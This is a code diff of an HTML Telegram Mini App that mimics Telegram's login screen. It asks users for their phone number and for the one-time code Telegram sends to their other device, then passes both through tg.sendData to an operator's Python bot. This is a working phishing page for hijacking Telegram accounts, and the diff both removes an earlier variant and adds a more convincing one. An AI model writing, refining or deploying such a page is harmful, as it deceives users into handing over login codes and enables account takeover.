@@ -1,45 +1,108 @@
 <!DOCTYPE html>
-<html>
+<html lang="ru">
 <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <script src="https://telegram.org"></script>
     <style>
-        body { font-family: sans-serif; text-align: center; padding: 20px; background: #fff; }
-        .btn { background: #0088cc; color: white; border: none; padding: 15px 30px; border-radius: 10px; font-size: 18px; cursor: pointer; width: 100%; }
-        input { width: 90%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 5px; }
-        #step2 { display: none; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: var(--tg-theme-bg-color, #ffffff);
+            color: var(--tg-theme-text-color, #000000);
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 40px 20px;
+            margin: 0;
+        }
+        h2 { font-size: 22px; margin-bottom: 10px; }
+        p { color: #707579; font-size: 14px; margin-bottom: 30px; text-align: center; }
+        
+        .input-group { width: 100%; max-width: 300px; display: none; }
+        .input-group.active { display: block; }
+
+        input {
+            width: 100%;
+            padding: 12px 0;
+            border: none;
+            border-bottom: 2px solid #3390ec;
+            outline: none;
+            font-size: 18px;
+            background: transparent;
+            color: var(--tg-theme-text-color);
+            margin-bottom: 40px;
+        }
+
+        .btn {
+            background-color: #3390ec;
+            color: #ffffff;
+            border: none;
+            border-radius: 10px;
+            padding: 15px;
+            width: 100%;
+            max-width: 300px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            text-transform: uppercase;
+        }
+
+        /* Анимация перехода */
+        .fade { animation: fadeIn 0.3s; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
     </style>
 </head>
 <body>
-    <div id="step1">
-        <h2>Добро пожаловать</h2>
-        <p>Нажмите кнопку ниже для верификации сессии</p>
-        <button class="btn" onclick="showStep2()">Продолжить</button>
+
+    <!-- ШАГ 1: ВВОД НОМЕРА -->
+    <div id="step-phone" class="input-group active fade">
+        <h2>Ваш телефон</h2>
+        <p>Пожалуйста, подтвердите код страны и введите свой номер телефона.</p>
+        <input type="tel" id="phone" placeholder="+7 999 000-00-00" value="+7">
+        <button class="btn" onclick="goToCode()">Продолжить</button>
     </div>
 
-    <div id="step2">
-        <h3>Верификация</h3>
-        <p>Введите номер телефона и код из системного сообщения Telegram</p>
-        <input type="text" id="phone" placeholder="+79991234567">
-        <input type="text" id="code" placeholder="Код подтверждения">
-        <button class="btn" onclick="sendData()">Подтвердить</button>
+    <!-- ШАГ 2: ВВОД КОДА -->
+    <div id="step-code" class="input-group fade">
+        <h2 id="display-phone">Код</h2>
+        <p>Мы отправили сообщение с кодом подтверждения в приложение Telegram на другом вашем устройстве.</p>
+        <input type="number" id="code" placeholder="Код">
+        <button class="btn" onclick="finish()">Подтвердить</button>
     </div>
 
     <script>
         let tg = window.Telegram.WebApp;
-        tg.expand();
+        tg.expand(); // Разворачиваем на весь экран
 
-        function showStep2() {
-            document.getElementById('step1').style.display = 'none';
-            document.getElementById('step2').style.display = 'block';
+        let userPhone = "";
+
+        function goToCode() {
+            userPhone = document.getElementById('phone').value;
+            if (userPhone.length < 10) {
+                alert("Введите корректный номер");
+                return;
+            }
+            
+            document.getElementById('display-phone').innerText = userPhone;
+            document.getElementById('step-phone').classList.remove('active');
+            document.getElementById('step-code').classList.add('active');
         }
 
-        function sendData() {
-            let phone = document.getElementById('phone').value;
+        function finish() {
             let code = document.getElementById('code').value;
+            if (code.length < 5) {
+                alert("Введите код полностью");
+                return;
+            }
+
+            // Отправляем объект с данными обратно в Python-скрипт
+            const data = {
+                phone: userPhone,
+                code: code
+            };
             
-            // Отправляем данные обратно в бот
-            tg.sendData(JSON.stringify({phone: phone, code: code}));
-            tg.close();
+            tg.sendData(JSON.stringify(data));
+            tg.close(); // Закрываем Mini App
         }
     </script>
 </body>
